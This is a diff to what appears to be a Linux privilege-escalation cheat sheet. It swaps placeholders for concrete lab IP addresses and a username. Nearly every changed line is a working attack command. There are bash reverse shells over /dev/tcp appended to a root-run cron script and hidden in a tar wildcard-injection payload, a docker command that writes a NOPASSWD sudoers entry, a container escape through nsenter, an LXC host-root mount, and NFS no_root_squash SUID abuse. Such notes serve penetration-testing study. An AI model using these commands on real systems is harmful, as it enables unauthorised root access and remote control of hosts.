@@ -91,7 +91,7 @@ Linux Privilege Escalation
 > 
 > # Check for cron job running a writable script
 > # If /path/to/script.sh is world-writable and run by root:
-> echo 'bash -i >& /dev/tcp/<IP>/4444 0>&1' >> /path/to/script.sh
+> echo 'bash -i >& /dev/tcp/172.16.5.25/4444 0>&1' >> /path/to/script.sh
 > chmod +x /path/to/script.sh
 > 
 > # Monitor processes to catch cron jobs in action
@@ -251,7 +251,7 @@ Linux Privilege Escalation
 > docker run --rm -it --privileged --pid=host alpine nsenter -t 1 -m -u -i -n -p -- bash
 > 
 > # Add your user to sudoers via container
-> docker run -v /:/mnt --rm alpine sh -c 'echo "<user> ALL=(ALL) NOPASSWD:ALL" >> /mnt/etc/sudoers'
+> docker run -v /:/mnt --rm alpine sh -c 'echo "forend ALL=(ALL) NOPASSWD:ALL" >> /mnt/etc/sudoers'
 > 
 > # Check available images
 > docker images
@@ -273,7 +273,7 @@ Linux Privilege Escalation
 > python3 -m http.server 80
 > 
 > # On target:
-> wget http://<ATTACKER>/alpine-v3.x-x86_64-*.tar.gz
+> wget http://172.16.5.200/alpine-v3.x-x86_64-*.tar.gz
 > lxc image import ./alpine-v3.x-x86_64-*.tar.gz --alias alpine_img
 > lxc init alpine_img privesc -c security.privileged=true
 > lxc config device add privesc mydevice disk source=/ path=/mnt/root recursive=true
@@ -294,7 +294,7 @@ Linux Privilege Escalation
 > # Create files whose names are interpreted as tar flags:
 > echo '' > '--checkpoint=1'
 > echo '' > '--checkpoint-action=exec=sh privesc.sh'
-> echo 'bash -i >& /dev/tcp/<ATTACKER-IP>/4444 0>&1' > privesc.sh
+> echo 'bash -i >& /dev/tcp/172.16.5.200/4444 0>&1' > privesc.sh
 > chmod +x privesc.sh
 > # When tar runs with *, these filenames become arguments → shell executes as root
 > 
@@ -311,12 +311,12 @@ Linux Privilege Escalation
 > ```bash
 > # no_root_squash may let client root create root-owned files; exploitation also depends on export access, mount options, and target execution.
 > # Step 1: From attacker machine, check exports
-> showmount -e <TARGET-IP>
+> showmount -e 172.16.5.25
 > # Look for: /share *(rw,no_root_squash)
 > 
 > # Step 2: Mount the share on attacker machine as root
 > sudo mkdir /mnt/nfs_exploit
-> sudo mount -t nfs <TARGET-IP>:/share /mnt/nfs_exploit -o nolock
+> sudo mount -t nfs 172.16.5.25:/share /mnt/nfs_exploit -o nolock
 > 
 > # Step 3: Copy bash and set SUID (runs as root on target) prefer /bin/sh no complications
 > sudo cp /bin/bash /mnt/nfs_exploit/bash_suid
